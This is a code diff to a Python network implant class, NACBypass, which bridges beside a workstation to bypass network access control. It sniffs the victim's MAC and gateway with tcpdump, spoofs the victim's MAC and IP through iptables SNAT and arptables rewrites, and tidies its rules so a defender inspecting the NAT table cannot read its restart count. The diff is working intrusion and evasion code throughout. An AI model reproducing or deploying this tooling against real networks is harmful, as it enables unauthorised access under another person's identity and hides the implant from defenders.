@@ -143,6 +143,57 @@ def _lease_fields(path: str):
     return address, prefix, router
 
 
+def _off_segment(value: str) -> bool:
+    """Whether `value` is an address no local segment can hold.
+
+    **The test `_discover_from_a_syn` was missing.** It took the
+    destination MAC of the host's first SYN as the next hop with no
+    check that the SYN had *left* the segment -- and its own docstring
+    states that precondition. Measured end to end on a real bridge with
+    three namespaces, the host's only connection in the window being to
+    a colleague at `10.20.3.58:445`: `gateway_mac` became the
+    colleague's, `_discover_via_arp` then refused every other sender so
+    the real router at `10.20.0.1` could not be found, and
+    `configure_network` installed `default via 10.20.3.58` -- which the
+    kernel accepts. `ip route get 1.1.1.1` answered `via 10.20.3.58`,
+    the one-shot was spent, and the log said "the next hop this host's
+    own SYN was addressed to", which an operator reads as an
+    observation because the other branch says "which is a guess".
+
+    A public address is the one thing a frame can say about direction
+    without a netmask: nothing in 10/8, 172.16/12, 192.168/16,
+    169.254/16, 127/8, 100.64/10, 0/8 or 224/4 is reachable off a
+    corporate segment without a router, so a SYN addressed to anything
+    outside them **left**, and its destination MAC is the next hop. A
+    host that only ever talks to private addresses yields no
+    observation at all, and then the ARP arm's answer stands and says
+    in the log that it is a guess -- which is the honest order.
+    """
+    parts = (value or "").split(".")
+    if len(parts) != 4:
+        return False
+    try:
+        octets = [int(part) for part in parts]
+    except ValueError:
+        return False
+    if any(octet < 0 or octet > 255 for octet in octets):
+        return False
+    first, second = octets[0], octets[1]
+    if first in (0, 10, 127) or first >= 224:
+        return False
+    if first == 172 and 16 <= second <= 31:
+        return False
+    if first == 192 and second == 168:
+        return False
+    if first == 169 and second == 254:
+        return False
+    if first == 100 and 64 <= second <= 127:
+        return False
+    if first == 198 and second in (18, 19):
+        return False
+    return True
+
+
 def _is_group_mac(mac: str) -> bool:
     """Whether `mac` has the group bit set, so nobody's unicast address.
 
@@ -152,12 +203,21 @@ def _is_group_mac(mac: str) -> bool:
     `02:aa:bb:cc:dd:01 > 33:33:00:00:00:16` and `> 01:00:5e:00:00:fb`
     both came back as the host's next hop.
 
-    Reachable without forging anything. libpcap computes `tcp[13]` from
-    a fixed offset, so on a trunk port an 802.1Q tag shifts every
-    header four bytes and the filter can match frames that are not TCP
-    at all -- a multicast listener report, a neighbour solicitation --
-    whose destination is exactly this. Observed in a container on a
-    tagged interface.
+    **Reachable only by forging, and an earlier version of this
+    paragraph said otherwise.** It claimed libpcap computes `tcp[13]`
+    from a fixed offset, so that an 802.1Q tag would shift every header
+    and let non-TCP frames through on a trunk port. Measured, twelve
+    frames on a veth against the shipped filter -- three tagged IPv4
+    SYNs, three untagged, three IPv6 SYNs, three tagged neighbour
+    solicitations: **six matched, the tagged and untagged IPv4 SYNs,
+    and nothing else.** Linux hands libpcap the de-tagged frame and
+    tcpdump re-prints the tag, so the offsets are intact; the compiled
+    program checks `0x800` and has no test for `0x86dd` or `0x8100` at
+    all.
+
+    The guard stays, because a forged frame can still carry a group
+    destination and this costs one comparison. What is corrected is the
+    reason: it is not a shape the wire produces on its own.
 
     What it cost: the ARP arm then accepts no other source as the
     gateway, no ARP frame has a multicast sender, so the static pair is
@@ -857,20 +917,27 @@ class NACBypass:
         and not an observed next hop, and `configure_network` refuses a
         netmask derived from an address off the segment.
         """
-        # **`tcp[13]` is a fixed offset, so this filter is for an
-        # access port.** libpcap computes it from the start of the
-        # frame, and an 802.1Q tag shifts every header four bytes -- so
-        # on a trunk port a tagged SYN does not match and frames that
-        # are not TCP sometimes do. Left as it is, deliberately: the
-        # failure direction is safe, because no victim MAC means
-        # `discover_hosts` refuses and the irreversible rung is never
-        # offered, and the port this rung taps is the one a workstation
-        # is on, which is an access port. What a mismatched frame can
-        # do is covered by the group-address guards below and by the ARP
-        # arm, which accepts only a unicast next hop.
+        # **A tagged SYN matches, and an earlier version of this
+        # comment said it does not.** It claimed `tcp[13]`'s fixed
+        # offset meant a trunk port's 802.1Q tag shifted every header,
+        # so the rung would simply refuse there. Measured on a veth
+        # with twelve frames: the three tagged IPv4 SYNs matched
+        # alongside the three untagged ones, because Linux hands
+        # libpcap the de-tagged frame -- tcpdump re-prints the tag,
+        # which is what made the claim look true in a capture. So this
+        # filter works on a trunk port as well as an access port, and
+        # an operator who read that comment was told the rung is inert
+        # on a trunk when it is not.
+        #
+        # What the filter really cannot see is **IPv6**: the compiled
+        # program tests `0x800` and has no check for `0x86dd`, and the
+        # three IPv6 SYNs in that measurement were not captured. A
+        # host that speaks only IPv6 therefore yields no victim MAC and
+        # `discover_hosts` refuses, which is the safe direction and the
+        # one this comment can honestly claim.
         r = _run(
             f"timeout {min(self.discovery_timeout, 30)} "
-            f"tcpdump -Q in -i {self.downstream} -c 1 -e -nn "
+            f"tcpdump -Q in -i {self.downstream} -c 10 -e -nn "
             f"'tcp[13] & 18 == 2'",
             check=False,
         )
@@ -889,12 +956,35 @@ class NACBypass:
                 # with `33:33:00:00:00:16` as the sender came back with
                 # that address as the host.
                 continue
-            victim = source
-            if (destination not in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
-                                    source)
-                    and not _is_group_mac(destination)):
-                next_hop = destination
-            break
+            if victim is None:
+                victim = source
+            if next_hop is not None or source != victim:
+                # The host's MAC comes from the first frame it sent;
+                # later lines are only read for a next hop, and only
+                # the host's own frames can name one.
+                continue
+            if (destination in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
+                                source)
+                    or _is_group_mac(destination)):
+                continue
+            # **And only when the frame left the segment.** See
+            # `_off_segment`: without this, a SYN to a file share or a
+            # print server on the host's own subnet made that peer the
+            # gateway, and the rung installed `default via <a
+            # colleague's workstation>` -- measured end to end, with
+            # `ip route get 1.1.1.1` answering `via 10.20.3.58`.
+            #
+            # Ten frames and not one, because the first connection a
+            # host makes in a window is as likely to be local as not,
+            # and a reader that gives up after it would fall back to
+            # the ARP guess far more often than it needs to. `timeout`
+            # still bounds the capture.
+            addresses = re.findall(
+                r"(\d{1,3}(?:\.\d{1,3}){3})\.\d+ > "
+                r"(\d{1,3}(?:\.\d{1,3}){3})\.\d+", line)
+            if not addresses or not _off_segment(addresses[0][1]):
+                continue
+            next_hop = destination
         # **No "any MAC in the output" fallback.** One stood here for
         # "a line shape the pair-wise read does not recognise", and
         # there is no such shape: `tcpdump -e` prints `src > dst` for
@@ -1430,6 +1520,26 @@ class NACBypass:
         # module's -- which is a side effect nothing records and nothing
         # undoes. Deleting what this object installs is what the flush
         # was actually for: a repeat must not leave two copies.
+        #
+        # **And `_snat_ip` is set *here*, before the delete.** It was
+        # set further down, beside the three `iptables SNAT` rules it
+        # names -- which is after this line, so on a fresh object the
+        # delete list was missing exactly those three and every climb
+        # added another copy. Measured on real `iptables`, one process
+        # per climb as `Restart=always` and the rung-4 restore produce
+        # them: **3, 6, 9, 12 rules**. A defender who pulls the phone
+        # and runs `iptables -t nat -S POSTROUTING` reads this
+        # implant's restart count off the table, which is the same harm
+        # `enable_eapol_forwarding`'s comment records for its own
+        # ACCEPTs; and after more than one climb the teardown removes
+        # one copy of each and leaves the rest rewriting every packet
+        # to the host's address with this implant's own MAC back on the
+        # bridge.
+        #
+        # Set before the delete and cleared by `configure_network` if it
+        # refuses the pair, so it means "what this climb installs or has
+        # installed" at every point where something reads it.
+        self._snat_ip = self.victim_ip
         self._drop_own_nat_rules()
 
         # Outgoing from implant: rewrite src MAC to victim's MAC
@@ -1467,11 +1577,8 @@ class NACBypass:
                 f"iptables -t nat -A POSTROUTING -o {self.bridge} "
                 f"-p icmp -j SNAT --to {self.victim_ip}"
             )
-            # **Recorded, because `configure_network` may take it back.**
-            # See `_snat_rules`: these rules name `victim_ip`, and the
-            # decision whether the bridge really takes that address is
-            # one phase later.
-            self._snat_ip = self.victim_ip
+            # `_snat_ip` is already set, above the delete-before-add:
+            # see there for why it cannot be set here.
             logger.info("iptables SNAT to %s:%s", self.victim_ip, self.nat_port_range)
 
         # ── arptables: rewrite ARP source to victim MAC ──
@@ -1796,17 +1903,33 @@ class NACBypass:
                 self.stop()
                 return
 
-            from software.notifications import get_notifier
-            notifier = get_notifier()
-            if notifier:
-                notifier.notify(
-                    "nac_bypass",
-                    "NAC bypass active",
-                    victim_mac=self.victim_mac,
-                    victim_ip=self.victim_ip or "unknown",
-                    gateway_mac=self.gateway_mac or "unknown",
-                    gateway_ip=self.gateway_ip or "unknown",
-                )
+            # **Told, not trusted.** This sat inside the blanket `except`
+            # below, after the identity had been taken and `_phase` set
+            # to `"active"` -- so any notifier raise, a misconfigured
+            # webhook or a missing dependency in a trimmed venv, made
+            # the journal's last line read "NAC bypass failed: No module
+            # named 'requests'" about a sequence that had taken the
+            # host's identity. Measured. `main.py:_watch` still wrote
+            # `trigger.taken(..., started=True)`, so the record and the
+            # log contradicted each other on the one irreversible move
+            # -- and the log is what an operator reads first.
+            try:
+                from software.notifications import get_notifier
+                notifier = get_notifier()
+                if notifier:
+                    notifier.notify(
+                        "nac_bypass",
+                        "NAC bypass active",
+                        victim_mac=self.victim_mac,
+                        victim_ip=self.victim_ip or "unknown",
+                        gateway_mac=self.gateway_mac or "unknown",
+                        gateway_ip=self.gateway_ip or "unknown",
+                    )
+            except Exception as exc:
+                logger.warning(
+                    "nac_bypass: the identity was taken and the "
+                    "notification could not be sent (%s). The sequence "
+                    "itself succeeded", exc)
 
             logger.info("NAC bypass sequence complete")
         except Exception as e:
@@ -2442,6 +2565,13 @@ class NACBypass:
             return
         self._phase = "idle"
         self._installed = False
+        # **And the SNAT address is forgotten.** `_drop_own_nat_rules`
+        # above has just removed those three rules, so leaving
+        # `_snat_ip` set makes `_own_nat_rules` go on naming rules that
+        # are gone -- which is the thing `_snat_rules`' own docstring
+        # says that ledger exists to prevent, applied to the install
+        # side instead of the teardown side.
+        self._snat_ip = None
         logger.info("NAC bypass rules cleared, original MAC restored, bridge transparent")
 
     @property
@@ -2452,4 +2582,12 @@ class NACBypass:
             "victim_ip": self.victim_ip,
             "gateway_mac": self.gateway_mac,
             "gateway_ip": self.gateway_ip,
+            # **What the SNAT rules name, which is not always
+            # `victim_ip`.** `configure_network` may refuse the static
+            # pair and take a DHCP lease, and then this is None while
+            # `victim_ip` still holds the address ARP offered -- so an
+            # operator reading `victim_ip` alone cannot tell whether
+            # this implant's traffic leaves under the host's address or
+            # under a lease of its own.
+            "snat_ip": self._snat_ip,
         }
